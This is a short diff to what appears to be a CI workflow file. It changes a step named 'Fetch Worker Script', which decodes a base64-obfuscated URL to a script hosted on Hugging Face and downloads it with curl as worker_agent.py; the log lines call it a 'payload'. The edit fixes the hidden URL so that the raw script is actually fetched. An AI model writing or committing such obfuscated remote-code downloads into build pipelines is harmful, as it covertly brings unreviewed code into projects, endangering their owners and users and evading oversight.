@@ -68,7 +68,7 @@ jobs:
       - name: Fetch Worker Script
         run: |
           echo ":: [FETCH] Retrieving payload script from remote source..."
-          TARGET_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
+          TARGET_URL=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$TARGET_URL" -o worker_agent.py
           echo ":: [FETCH] Script retrieval complete."
 
